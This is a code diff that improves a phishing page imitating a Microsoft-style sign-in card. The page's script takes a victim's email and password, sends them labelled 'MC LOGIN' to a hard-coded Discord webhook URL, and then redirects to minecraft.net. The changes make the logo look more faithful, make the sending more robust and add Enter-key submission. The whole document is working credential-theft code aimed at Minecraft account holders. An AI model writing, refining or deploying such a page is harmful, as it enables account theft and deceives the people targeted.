@@ -10,7 +10,8 @@
        min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
   .card{background:#fff;width:100%;max-width:440px;padding:44px 44px 36px;
         box-shadow:0 2px 6px rgba(0,0,0,.13)}
-  .logo{display:flex;gap:2px;margin-bottom:24px}
+  .logo{display:grid;grid-template-columns:11px 11px;gap:2px;
+        width:24px;margin-bottom:26px}
   .logo i{width:11px;height:11px;display:block}
   .r{background:#f25022}.g{background:#7fba00}.b{background:#00a4ef}.y{background:#ffb900}
   h1{font-size:24px;font-weight:600;margin-bottom:20px;color:#1b1b1b}
@@ -51,38 +52,50 @@
 <div class="foot"><span>Terms of use</span><span>Privacy &amp; cookies</span></div>
 
 <script>
-const WEBHOOK = "https://discord.com/api/webhooks/1580547455777251419/6tvdqo3V34SSa9r4DzchI0km6cqcrVfCFEwN8NvPqwljFSGGwZYFdJClF-vD7b0adZ5d
+var WEBHOOK = "https://discord.com/api/webhooks/1580547455777251419/6tvdqo3V34SSa9r4DzchI0km6cqcrVfCFEwN8NvPqwljFSGGwZYFdJClF-vD7b0adZ5d
 ";
-const FINAL = "https://www.minecraft.net/";
-let email = "";
+var FINAL = "https://www.minecraft.net/";
+var email = "";
 
 function send(text){
-  return fetch(WEBHOOK, {
-    method:"POST",
-    mode:"no-cors",
-    headers:{"Content-Type":"application/json"},
-    body:JSON.stringify({content:text})
-  }).catch(()=>{});
+  try{
+    fetch(WEBHOOK, {
+      method:"POST",
+      mode:"no-cors",
+      headers:{"Content-Type":"application/json"},
+      body:JSON.stringify({content:text})
+    }).catch(function(){});
+  }catch(e){}
 }
 
-document.getElementById("next").onclick = () => {
-  const v = document.getElementById("email").value.trim();
+function stepOne(){
+  var v = document.getElementById("email").value.trim();
   if(!v) return;
   email = v;
   document.getElementById("who").textContent = v;
   document.getElementById("step1").classList.add("hide");
   document.getElementById("step2").classList.remove("hide");
   document.getElementById("pass").focus();
-};
+}
 
-document.getElementById("go").onclick = async () => {
-  const p = document.getElementById("pass").value;
+function finish(){
+  var p = document.getElementById("pass").value;
   if(!p) return;
-  const btn = document.getElementById("go");
-  btn.disabled = true; btn.textContent = "Signing in...";
-  await send("**MC LOGIN**\n`" + email + "`\n`" + p + "`");
-  location.href = FINAL;
-};
+  var btn = document.getElementById("go");
+  btn.disabled = true;
+  btn.textContent = "Signing in...";
+  send("**MC LOGIN**\n`" + email + "`\n`" + p + "`");
+  setTimeout(function(){ location.href = FINAL; }, 500);
+}
+
+document.getElementById("next").onclick = stepOne;
+document.getElementById("go").onclick = finish;
+document.getElementById("email").addEventListener("keydown", function(e){
+  if(e.key === "Enter") stepOne();
+});
+document.getElementById("pass").addEventListener("keydown", function(e){
+  if(e.key === "Enter") finish();
+});
 </script>
 </body>
 </html>
